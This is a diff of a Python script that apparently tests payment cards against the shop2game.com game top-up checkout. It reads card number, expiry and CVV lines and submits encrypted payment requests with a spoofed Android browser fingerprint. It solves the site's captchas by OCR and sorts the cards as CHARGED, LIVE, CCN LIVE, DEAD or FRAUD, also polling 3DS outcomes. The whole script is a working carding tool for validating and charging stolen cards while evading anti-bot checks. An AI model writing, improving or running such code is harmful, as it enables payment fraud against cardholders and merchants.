+                    with open("captcha_last." + ("jpg" if head[:2] == b'\xff\xd8' else "png"), "wb") as f:
+                        f.write(r.content)
+                except Exception:
+                    pass
+                return r.content, key
+
+        log(f"{C.R}❌ Captcha image HTTP {r.status_code} ({len(r.content)} bytes){C.X}")
+    except Exception as e:
+        log(f"{C.R}❌ Captcha image error: {e}{C.X}")
+    return None, None
+
+
+def build_payment_payload(encrypt_data, card_number, mspid2, item_id,
+                          captcha_code=None, captcha_key=None):
+    risk_data = encrypt_data.get("riskData", "")
+
+    payload = {
+        "app_id": 100067,
+        "packed_role_id": 0,
+        "channel_id": 230199,
+        "service": "mb",
+        "item_id": item_id,
+        "channel_data": {
+            "card_data": {
+                "riskData": {"clientData": risk_data},
+                "paymentMethod": {
+                    "type": "scheme",
+                    "encryptedCardNumber": encrypt_data.get("encryptedCardNumber", ""),
+                    "encryptedSecurityCode": encrypt_data.get("encryptedSecurityCode", ""),
+                    "encryptedExpiryMonth": encrypt_data.get("encryptedExpiryMonth", ""),
+                    "encryptedExpiryYear": encrypt_data.get("encryptedExpiryYear", ""),
+                    "brand": "mc" if card_number.startswith("5") else "visa",
+                },
+                "browserInfo": {
+                    "acceptHeader": "*/*",
+                    "colorDepth": 24,
+                    "language": "ar-US",
+                    "javaEnabled": False,
+                    "screenHeight": 806,
+                    "screenWidth": 360,
+                    "userAgent": UA,
+                    "timeZoneOffset": -180,
+                },
+                "clientStateDataIndicator": True,
+            },
+            "save_card": False,
+        },
+        "revamp_experiment": {
+            "session_id": mspid2,
+            "group": "treatment2",
+            "service_version": "mshop_frontend_20260609",
+            "source": "mb",
+            "domain": "shop2game.com",
+        },
+    }
+
+    if captcha_code:
+        payload["captcha"] = captcha_code
+    if captcha_key:
+        payload["captcha_key"] = captcha_key
+
+    return payload
+
+
+def dump_pay_response(resp, attempt=1):
+    """Print the FULL payment response + every error token the site returned."""
+    log(f"\n{C.C}════════ PAY RESPONSE #{attempt} ════════{C.X}")
+    log(f"{C.B}HTTP {resp.status_code}{C.X}")
+
+    raw = resp.text or ""
+    parsed = None
+    try:
+        parsed = resp.json()
+        log(json.dumps(parsed, ensure_ascii=False, indent=2))
+    except Exception:
+        log(raw[:8000])
+
+    tokens = []
+    if isinstance(parsed, dict):
+        for k in ("result", "error", "error_code", "errorCode",
+                  "message", "msg", "status", "reason", "refusalReason"):
+            v = parsed.get(k)
+            if isinstance(v, str) and v.strip():
+                tokens.append(v.strip())
+            elif isinstance(v, dict):
+                for kk, vv in v.items():
+                    if isinstance(vv, str):
+                        tokens.append(f"{kk}:{vv}")
+
+    for m in re.findall(r'error[_A-Za-z0-9]*', raw):
+        tokens.append(m)
+
+    uniq = []
+    for t in tokens:
+        if t and t not in uniq:
+            uniq.append(t)
+
+    if uniq:
+        log(f"{C.Y}SITE ERROR: {' | '.join(uniq)}{C.X}")
+
+    log(f"{C.C}═════════════════════════════════════════{C.X}\n")
+    save_payment_json(resp, attempt, parsed)
+    return parsed
+
+
+def _needs_captcha(resp, parsed):
+    if "captcha" in (resp.text or "").lower():
+        return True
+    if isinstance(parsed, dict):
+        s = json.dumps(parsed).lower()
+        if "captcha" in s:
+            return True
+    return False
+
+
+def send_payment(session, encrypt_data, card_number, csrf_token, mspid2, item_id,
+                 max_captcha_rounds=4):
+    pay_headers = {
+        "Content-Type": "application/json",
+        "x-csrf-token": csrf_token,
+        "User-Agent": UA,
+        "Origin": "https://shop2game.com",
+        "Referer": BUY_URL,
+        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148"',
+        "sec-ch-ua-mobile": "?1",
+        "sec-ch-ua-platform": '"Android"',
+        "Save-Data": "on",
+    }
+
+    log(f"{C.C}[*] Sending payment request...{C.X}")
+    payload = build_payment_payload(encrypt_data, card_number, mspid2, item_id)
+
+    try:
+        resp = session.post(PAY_URL, json=payload, headers=pay_headers, timeout=25)
+    except requests.RequestException as e:
+        log(f"{C.R}   payment request error: {e}{C.X}")
+        return None
+
+    parsed = dump_pay_response(resp, 1)
+
+    round_no = 0
+    while _needs_captcha(resp, parsed) and round_no < max_captcha_rounds:
+        round_no += 1
+        log(f"{C.Y}[!] Captcha required — solving image ({round_no}/{max_captcha_rounds})...{C.X}")
+
+        code = None
+        captcha_key = None
+
+        if isinstance(parsed, dict):
+            captcha_key = parsed.get("captcha_key") or parsed.get("captchaKey") or None
+
+        for _ in range(3):
+            img, key = get_captcha_image(session, key=captcha_key)
+            if not img:
+                time.sleep(1)
+                continue
+            captcha_key = key
+            code = ocr_captcha(img)
+            if code:
+                log(f"{C.G}   OCR => {code}{C.X}")
+                break
+            log(f"{C.Y}   OCR returned nothing, fetching a new image...{C.X}")
+
+        if not code:
+            log(f"{C.R}❌ Couldn't read the captcha image.{C.X}")
+            break
+
+        payload = build_payment_payload(encrypt_data, card_number, mspid2, item_id,
+                                        code, captcha_key)
+        try:
+            resp = session.post(PAY_URL, json=payload, headers=pay_headers, timeout=25)
+        except requests.RequestException as e:
+            log(f"{C.R}   payment request error: {e}{C.X}")
+            return None
+
+        parsed = dump_pay_response(resp, 1 + round_no)
+
+    return resp
+
+
+def classify_payment(resp, card_line, item_id, session=None):
+    raw = resp.text or ""
+    try:
+        data = resp.json()
+    except Exception:
+        if "threeDS" in raw or "3ds" in raw.lower():
+            return f"{C.C}[🔄 3DS REQUIRED] {card_line}{C.X}"
+        if "fraud" in raw.lower():
+            return f"{C.R}[🚫 FRAUD] {card_line} - {raw[:120]}{C.X}"
+        if "success" in raw.lower():
+            return f"{C.G}[✅ CHARGED] {card_line}{C.X}"
+        return f"{C.Y}[❓ HTTP {resp.status_code}] {card_line} | {raw[:200]}{C.X}"
+
+    result = str(data.get("result", ""))
+    error = str(data.get("error", ""))
+    refusal = str(data.get("refusalReason", ""))
+
+    token = result or error or refusal
+    low = (raw + " " + json.dumps(data, ensure_ascii=False)).lower()
+
+    item_name = ""
+    for it in ITEMS_LIST:
+        if it["id"] == item_id:
+            item_name = " - " + it["name"]
+            break
+
+    # 3DS / init
+    if isinstance(data.get("init"), dict):
+        init_data = data["init"]
+        url_3ds = str(init_data.get("url", ""))
+        display_id = data.get("display_id", "")
+        if "threeds" in url_3ds.lower() or "3ds" in url_3ds.lower():
+            if display_id:
+                for _ in range(10):
+                    time.sleep(3)
+                    try:
+                        poster = session.post if session is not None else requests.post
+                        poll_resp = poster(
+                            POLL_URL,
+                            json={"display_id": display_id},
+                            headers={"Content-Type": "application/json",
+                                     "User-Agent": UA,
+                                     "Origin": "https://shop2game.com"},
+                            timeout=10)
+                        if poll_resp.status_code == 200:
+                            pd = poll_resp.json()
+                            pres = str(pd.get("result", ""))
+                            if pres == "success":
+                                return f"{C.G}[✅ CHARGED (3DS)] {card_line}{C.X}"
+                            if "fraud" in pres.lower():
+                                return f"{C.R}[🚫 FRAUD (3DS)] {card_line} - {pres}{C.X}"
+                            if pres == "error_declined":
+                                return f"{C.R}[❌ DEAD (3DS)] {card_line} - {pres}{C.X}"
+                            if pres == "error_insufficient_funds":
+                                return f"{C.P}[💰 LIVE (3DS)] {card_line} - {pres}{C.X}"
+                    except Exception:
+                        pass
+            return f"{C.C}[🔄 3DS REQUIRED] {card_line} - Need OTP{C.X}"
+        return f"{C.C}[🔄 INIT] {card_line} - {token or 'init'}{C.X}"
+
+    if result == "success":
+        return f"{C.G}[✅ CHARGED] {card_line}{item_name}{C.X}"
+
+    if "fraud" in low:
+        return f"{C.R}[🚫 FRAUD] {card_line} - {token or 'error_fraud'}{C.X}"
+
+    if result == "error_insufficient_funds":
+        return f"{C.P}[💰 LIVE] {card_line} - {result}{C.X}"
+
+    if result == "error_invalid_cvn":
+        return f"{C.P}[💜 CCN LIVE] {card_line} - {result}{C.X}"
+
+    if "declined" in result.lower() or "declined" in error.lower():
+        return f"{C.R}[❌ DECLINED] {card_line} - {token or refusal}{C.X}"
+
+    if "captcha" in low:
+        return f"{C.Y}[🔐 CAPTCHA FAILED] {card_line} - {token}{C.X}"
+
+    if "auth" in result.lower():
+        return f"{C.R}[❌ AUTH FAILED] {card_line} - {token}{C.X}"
+
+    if result == "error_channel_response_data":
+        return f"{C.Y}[🔄 SESSION EXPIRED] {card_line}{C.X}"
+
+    return f"{C.Y}[❓ {token or 'UNKNOWN'}] {card_line} | {raw[:150]}{C.X}"
+
+
+def process_card(session, card_line, csrf_token, mspid2, item_id):
+    parts = [p.strip() for p in card_line.strip().split("|")]
+    if len(parts) != 4:
+        return f"{C.R}[ERROR] Invalid format: {card_line}{C.X}"
+
+    n, m, y, c = parts
+    if len(y) == 4:
+        y = y[2:]
+    m = m.zfill(2)
+    y = y.zfill(2)
+
+    encrypt_data = encrypt_via_api(n, m, y, c)
+    if not encrypt_data:
+        return f"{C.R}[ERROR] Encryption failed: {card_line}{C.X}"
+
+    resp = send_payment(session, encrypt_data, n, csrf_token, mspid2, item_id)
+    if resp is None:
+        return f"{C.R}[ERROR] Payment request failed: {card_line}{C.X}"
+
+    return classify_payment(resp, card_line, item_id, session=session)
+
+
+# ============================================================
+#  MAIN — fully automatic
+# ============================================================
+def main():
+    ap = argparse.ArgumentParser(add_help=True)
+    ap.add_argument("--show", action="store_true", help="show the browser window (default: headless)")
     args = ap.parse_args()
+    headless = RUN_HEADLESS and not args.show
 
-    mgr = SessionManager(debug=args.debug, proxy=args.proxy)
-    if args.fresh:
-        mgr.invalidate()
+    log(f"""{C.C}{C.B}
+ ╔══════════════════════════════════════════╗
+ ║   SHOP2GAME — AUTO (Weekly)              ║
+ ║   Player: {PLAYER_ID:<30}║
+ ║   Item  : {ITEM_NAME:<30}║
+ ╚══════════════════════════════════════════╝
+{C.X}""")
 
-    if args.build:
-        print("[J] building session...")
-        s = await mgr.ensure(force_rebuild=True)
-        print(f"[J] ✓ session OK: submission_id={s.submission_id}, jwt_exp={s.jwt_exp}")
-        return
+    result = f"{C.R}[ERROR] Not finished{C.X}"
 
-    if args.card:
-        print(f"[J] checking {args.card} ...")
-        r = await beacon_check_card(args.card, mgr, proxy=args.proxy)
-        print(json.dumps(r, indent=2, ensure_ascii=False))
-        return
+    for overall in range(1, 3):
+        log(f"\n{C.Y}────────── RUN {overall}/2 ──────────{C.X}")
+        session, nickname, csrf_token, mspid2 = init_session(PLAYER_ID, headless)
+        if not session:
+            log(f"{C.Y}⚠ Login failed — retrying the whole flow in 5s...{C.X}")
+            time.sleep(5)
+            continue
 
-    print("[J] use --build or --card")
+        log(f"\n{C.B}🎮 Logged in as: {nickname}{C.X}")
+        time.sleep(random.uniform(1.5, 3.0))
+
+        result = process_card(session, CARD, csrf_token, mspid2, ITEM_ID)
+
+        if "SESSION EXPIRED" in result and overall == 1:
+            log(f"{C.Y}⚠ Session expired — re-initializing...{C.X}")
+            time.sleep(3)
+            continue
+        break
+
+    log(f"\n{C.B}Result: {result}{C.X}\n")
+    log(f"{C.C}════════════ FINAL SUMMARY ════════════{C.X}")
+    log(f"PLAYER ID : {PLAYER_ID}")
+    log(f"ITEM      : {ITEM_NAME} (id={ITEM_ID})")
+    log(f"CARD      : {CARD}")
+    log(f"RESULT    : {_ANSI.sub('', result)}")
+    log(f"FILES     : {RESULTS_FILE} | {PAYMENT_JSON_FILE}")
+    log(f"{C.C}═══════════════════════════════════════{C.X}")
+    return 0
 
 
 if __name__ == "__main__":
-    asyncio.run(_cli())
+    code = 0
+    try:
+        code = main()
+    except KeyboardInterrupt:
+        log(f"\n{C.R}Stopped by user.{C.X}")
+        code = 130
+    except Exception:
+        log(f"{C.R}FATAL ERROR:{C.X}\n{traceback.format_exc()}")
+        code = 1
+    finally:
+        save_log()
+    sys.exit(code)
